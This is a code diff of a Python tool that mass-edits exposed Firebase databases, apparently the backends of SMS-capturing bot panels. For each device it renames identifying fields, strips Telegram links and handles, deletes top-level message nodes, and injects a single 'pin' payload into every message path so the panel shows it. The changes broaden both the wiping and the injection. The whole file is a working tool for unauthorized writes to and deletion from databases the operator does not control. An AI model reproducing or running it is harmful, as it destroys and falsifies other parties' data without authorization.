@@ -17,10 +17,14 @@ URL_REGEX = re.compile(
 )
 
 FAST_DEVICE_PATHS = ["clients"] + [p for p in DEVICE_PATHS if p != "clients"]
-MSG_HINTS = ("msg", "message", "sms", "inbox", "received", "box", "otp", "pin", "chat")
+MSG_HINTS = ("msg", "message", "sms", "inbox", "received", "box", "otp", "pin", "chat", "notif")
 
-TOP_MSG_PATHS = ["sms", "messages", "inbox", "receivedMessages", "msg_box", "pin_msg_box"]
-DEVICE_MSG_FIELDS = ["sms", "messages", "smsList", "inbox", "inboxSms", "msg", "msgList", "receivedMessages"]
+TOP_MSG_PATHS = ["sms", "messages", "inbox", "receivedMessages", "notifications", "notif"]
+DEVICE_MSG_FIELDS = [
+    "sms", "messages", "smsList", "sms_list", "inbox", "inboxSms",
+    "msg", "msgList", "texts", "receivedMessages", "msg_box", "pin_msg_box",
+    "notifications", "notif"
+]
 
 KEEP_VALUE_KEYS = {
     "active", "online", "isOnline", "connected", "state", "status",
@@ -47,6 +51,12 @@ FORCE_RENAME_KEYS = {
     "nickname", "alias", "showName", "deviceNickname", "deviceTitle",
     "customName", "custom_name", "devName", "modelName",
     "txt", "text_name", "device_txt", "banner", "note", "remark", "desc",
+    "botName", "appName", "senderName", "sender", "fromName", "ownerName",
+    "sim", "soperator", "simOperatorName", "carrier", "networkCarrier",
+    "manufacturer", "make", "brand", "osName", "androidBrand",
+    "deviceBrand", "deviceManufacturer", "deviceInfoName", "aliasName",
+    "display", "showName", "appTitle", "panelName", "panelTitle",
+    "owner", "adminName", "admin", "user", "userTag",
 }
 
 URL_RE = re.compile(r"^https?://", re.IGNORECASE)
@@ -55,8 +65,8 @@ PUSH_ID_RE = re.compile(r"^-M[a-zA-Z0-9_-]{10,}$")
 ISO_DATE_RE = re.compile(r"^\d{4}-\d{2}-\d{2}T")
 DATE_STR_RE = re.compile(r"^\d{2}-\d{2}-\d{4}")
 ONLINE_WORDS = {"online", "offline", "true", "false", "active", "inactive"}
-
-_MSG_PATH_CACHE: dict[str, list[str]] = {}
+VIA_AT_RE = re.compile(r"via\s+@\S+", re.IGNORECASE)
+TELEGRAM_LINK_RE = re.compile(r"https?://t\.me/\S+", re.IGNORECASE)
 
 
 def extract_firebase_urls(text: str) -> list[str]:
@@ -157,7 +167,7 @@ def _should_replace(key: str, val: str, new_name: str) -> bool:
         return False
     if key in KEEP_VALUE_KEYS:
         return False
-    if URL_RE.match(s) or PUSH_ID_RE.match(s):
+    if PUSH_ID_RE.match(s):
         return False
     if ISO_DATE_RE.match(s) or DATE_STR_RE.match(s):
         return False
@@ -173,6 +183,10 @@ def _should_replace(key: str, val: str, new_name: str) -> bool:
         return True
     if "@" in s or " " in s or any(ord(c) > 0x7F for c in s):
         return True
+    if TELEGRAM_LINK_RE.search(s):
+        return True
+    if URL_RE.match(s):
+        return True
     return False
 
 
@@ -183,14 +197,27 @@ def scrub_device(obj, new_name: str, parent_key: str = ""):
             if isinstance(v, (dict, list)):
                 out[k] = scrub_device(v, new_name, k)
             elif isinstance(v, str):
-                out[k] = new_name if _should_replace(k, v, new_name) else v
+                s = v.strip()
+                if VIA_AT_RE.search(s) or TELEGRAM_LINK_RE.search(s) or "@" in s:
+                    out[k] = new_name
+                elif _should_replace(k, s, new_name):
+                    out[k] = new_name
+                else:
+                    out[k] = v
             else:
                 out[k] = v
         return out
     if isinstance(obj, list):
         return [
             scrub_device(i, new_name, parent_key) if isinstance(i, (dict, list))
-            else (new_name if _should_replace(parent_key, i, new_name) else i)
+            else (
+                new_name
+                if isinstance(i, str) and (
+                    VIA_AT_RE.search(i) or TELEGRAM_LINK_RE.search(i) or "@" in i
+                    or _should_replace(parent_key, i, new_name)
+                )
+                else i
+            )
             for i in obj
         ]
     return obj
@@ -222,6 +249,8 @@ class FirebaseClient:
     async def put_json(self, url: str, data) -> bool:
         try:
             r = await self._client.put(url, json=data)
+            if r.status_code in (423, 429):
+                return False
             return 200 <= r.status_code < 300
         except Exception:
             return False
@@ -270,14 +299,7 @@ class FirebaseClient:
                     online += 1
         return {"total": total, "online": online, "offline": max(0, total - online)}
 
-    async def process_device(self, db_url, auth, dev_id, dev_path, payload, new_name, delete_old: bool = True):
-        """
-        1) GET device
-        2) scrub + rename + set nested sms/messages/lastMessage to pin payload
-        3) PUT device
-        4) If delete_old: delete old top-level message nodes
-        5) PUT pin into /sms/{dev_id}/{key}, /messages/{dev_id}/{key} — actual separate PUTs (guaranteed landing)
-        """
+    async def process_device(self, db_url, auth, dev_id, dev_path, payload, new_name):
         q = self._q(auth)
         dev_url = f"{db_url}/{dev_path}/{dev_id}.json{q}"
         dev_data = await self.get_json(dev_url)
@@ -295,20 +317,23 @@ class FirebaseClient:
                 "operator", "operatorName", "service_provider", "serviceProvider",
                 "brandName", "modelName", "txt", "nickname", "alias",
                 "userName", "username", "phoneName", "phone_name",
+                "botName", "appName", "senderName", "sender", "fromName", "ownerName",
+                "manufacturer", "make", "brand", "osName", "androidBrand",
             ]
             for k in forced_top:
                 scrubbed[k] = new_name
 
-            for nested in ("info", "deviceInfo", "metadata", "details"):
+            for nested in ("info", "deviceInfo", "metadata", "details", "system"):
                 if isinstance(scrubbed.get(nested), dict):
                     for k in forced_top:
-                        if k in scrubbed[nested]:
+                        if k in scrubbed[nested] or True:
                             scrubbed[nested][k] = new_name
 
-            # Put the pin message directly inside device object as well (so panel reading dev.sms / dev.lastMessage sees it)
+            # Wipe nested message containers — only our single pin
             key_inline = make_push_key()
-            scrubbed["sms"] = {key_inline: payload}
-            scrubbed["messages"] = {key_inline: payload}
+            for field in DEVICE_MSG_FIELDS:
+                scrubbed[field] = {key_inline: payload}
+
             scrubbed["lastMessage"] = payload
             scrubbed["lastSms"] = payload
             scrubbed["last_msg"] = payload
@@ -317,24 +342,18 @@ class FirebaseClient:
 
             await self.put_json(dev_url, scrubbed)
 
-        # Top-level message paths: wipe + PUT new pin individually
         key = make_push_key()
-        if delete_old:
-            for mpath in ["sms", "messages", "inbox", "receivedMessages"]:
-                await self.delete(f"{db_url}/{mpath}/{dev_id}.json{q}")
+        # Wipe top-level message nodes
+        for mpath in TOP_MSG_PATHS:
+            await self.delete(f"{db_url}/{mpath}/{dev_id}.json{q}")
 
-        # PUT pin into /sms and /messages individually — never PATCH giant body
-        await self.put_json(f"{db_url}/sms/{dev_id}/{key}.json{q}", payload)
-        await self.put_json(f"{db_url}/messages/{dev_id}/{key}.json{q}", payload)
-        await self.put_json(f"{db_url}/inbox/{dev_id}/{key}.json{q}", payload)
+        # Inject pin in every message path so whichever the panel reads, it sees ours
+        for mpath in ["sms", "messages", "inbox", "receivedMessages", "notifications"]:
+            await self.put_json(f"{db_url}/{mpath}/{dev_id}/{key}.json{q}", payload)
 
         return True
 
-    async def process_db(self, db_url: str, auth: Optional[str], payload: dict, new_name: str, max_devices: int = 200):
-        """
-        Process up to max_devices per DB per cycle so loop stays fast.
-        Returns {"ok", "devices", "success", "stats"}.
-        """
+    async def process_db(self, db_url: str, auth: Optional[str], payload: dict, new_name: str, max_devices: int = 80):
         disc = await self.discover_devices(db_url, auth)
         if not disc:
             return {"ok": False, "devices": 0, "success": 0, "stats": None}
@@ -346,9 +365,7 @@ class FirebaseClient:
             for dev_id in entry["ids"]:
                 all_devs.append((entry["path"], dev_id))
 
-        # limit per cycle for very large DBs
         selected = all_devs[:max_devices]
-
         sem = asyncio.Semaphore(25)
 
         async def worker(dpath, dev_id):
